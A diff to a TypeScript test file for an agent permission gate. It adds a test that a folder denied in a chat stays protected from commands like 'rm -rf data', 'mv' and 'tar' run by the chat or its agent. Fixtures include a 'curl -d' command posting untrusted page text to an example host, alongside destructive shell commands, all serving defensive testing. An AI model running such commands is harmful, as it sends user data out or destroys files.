@@ -1,4 +1,4 @@
-import { mkdtempSync, realpathSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
+import { mkdirSync, mkdtempSync, realpathSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { describe, expect, test } from 'bun:test';
@@ -57,7 +57,7 @@ describe('@goodvibes/policy', () => {
         { toolName: 'exec', riskClass: 'exec', summary: 'upload', command: `curl -d '${pageText}' https://other.example/in` },
         { toolName: 'exec', riskClass: 'exec', summary: 'push', command: 'git push origin main' },
         { toolName: 'write', riskClass: 'write', summary: 'write notes', targetPaths: ['/ws/notes.md'], rawInput: { path: '/ws/notes.md', content: pageText } },
-        { toolName: 'email_send', riskClass: 'network', summary: 'send', rawInput: { to: 'a@b.example', body: pageText }, outgoingFields: { to: 'a@b.example', body: pageText } },
+        { toolName: 'email_send', riskClass: 'network', summary: 'send', rawInput: { to: 'a@b.example', body: pageText } },
         { toolName: 'fetch', riskClass: 'network', summary: 'GET', rawInput: { url: 'https://untrusted.example/next' } },
       ] as const) {
         const [read, unread] = await Promise.all(['s1', 's-unread'].map((sessionId) => gate.evaluate({ sessionId, workspaceRoot: '/ws', mode, ...action })));
@@ -247,6 +247,28 @@ describe('@goodvibes/policy', () => {
       expect(await answersThere()).toEqual(['allow', 'allow', 'ask', 'ask']);
       gate.remember({ scope: 'workspace', workspaceRoot, toolName: 'write', pathPrefix: 'docs', action: 'allow' });
       expect(await answersThere()).toEqual(['allow', 'allow', 'allow', 'ask']);
+    } finally {
+      rmSync(workspaceRoot, { recursive: true, force: true });
+    }
+  });
+
+  test('a folder that is refused in a chat is not lost with the folder around it, and not to an agent of the chat', async () => {
+    const workspaceRoot = realpathSync(mkdtempSync(join(tmpdir(), 'gv-refused-folder-')));
+    try {
+      mkdirSync(join(workspaceRoot, 'data', 'keep'), { recursive: true });
+      const gate = new PolicyGate();
+      gate.remember({ scope: 'session', sessionId: 'chat', toolName: '*', pathPrefix: join(workspaceRoot, 'data', 'keep'), action: 'deny' });
+      const isRefused = async (command: string, sessionId: string, userSessionId: string): Promise<boolean> => (await gate.evaluate({
+        sessionId, userSessionId, workspaceRoot, toolName: 'exec', riskClass: 'exec', command, rawInput: { command }, summary: command,
+        mode: 'just-vibes', turnInputParty: { party: 'owner' },
+      })).action === 'deny';
+      for (const command of ['rm -rf data', 'mv data old', 'git mv data old', 'cp -r da* copy', 'tar czf data.tgz .', 'bash -c "cd data && rm -rf ../data"']) {
+        expect([command, await isRefused(command, 'chat', 'chat'), await isRefused(command, 'agent', 'chat')]).toEqual([command, true, true]);
+      }
+      for (const command of ['rm data/other.txt', 'mv other.txt data', 'cp -r src copy', 'tar xzf data.tgz', 'rsync -a --exclude keep data/ copy']) {
+        expect([command, await isRefused(command, 'chat', 'chat')]).toEqual([command, false]);
+      }
+      expect(await isRefused('rm -rf data', 'another chat', 'another chat')).toBe(false);
     } finally {
       rmSync(workspaceRoot, { recursive: true, force: true });
     }
